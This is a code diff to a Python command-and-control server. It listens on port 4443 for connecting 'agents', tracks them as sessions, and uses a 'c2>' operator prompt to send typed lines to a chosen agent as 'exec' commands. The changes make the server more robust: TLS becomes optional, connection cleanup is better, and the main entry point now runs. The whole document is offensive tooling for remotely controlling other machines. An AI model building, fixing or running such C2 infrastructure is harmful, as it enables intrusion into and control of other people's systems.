@@ -3,7 +3,6 @@
 import asyncio
 import json
 import logging
-import socket
 import struct
 import ssl
 import uuid
@@ -36,8 +35,13 @@ async def handle_agent(reader, writer):
     except Exception as e:
         log.info(f"agent {aid} gone: {e}")
     finally:
-        if aid in sessions: del sessions[aid]
-        writer.close()
+        if aid in sessions:
+            del sessions[aid]
+        try:
+            writer.close()
+            await writer.wait_closed()
+        except Exception:
+            pass
 
 async def send_frame(writer, obj):
     data = json.dumps(obj).encode()
@@ -49,7 +53,8 @@ async def cli():
     while True:
         line = await asyncio.get_event_loop().run_in_executor(None, input, "c2> ")
         parts = line.strip().split(maxsplit=1)
-        if not parts: continue
+        if not parts:
+            continue
         cmd = parts[0]
         if cmd == "agents":
             print(list(sessions.keys()))
@@ -61,15 +66,21 @@ async def cli():
         elif current and current in sessions:
             await send_frame(sessions[current]["writer"], {"type": "exec", "cmd": line})
 
-if __name__ == "__main__":
-    asyncio.run(main())
-
 async def main():
-    ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
-    if Path("server.crt").is_file():
+    ctx = None
+    if Path("server.crt").is_file() and Path("server.key").is_file():
+        ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
         ctx.load_cert_chain("server.crt", "server.key")
-    server = await asyncio.start_server(handle_agent, "0.0.0.0", 4443, ssl=ctx if Path("server.crt").is_file() else None)
+        print("TLS enabled")
+    else:
+        print("TLS disabled (no server.crt/server.key)")
+    server = await asyncio.start_server(
+        handle_agent, "0.0.0.0", 4443, ssl=ctx
+    )
     print("listening 4443")
     asyncio.create_task(cli())
     async with server:
         await server.serve_forever()
+
+if __name__ == "__main__":
+    asyncio.run(main())
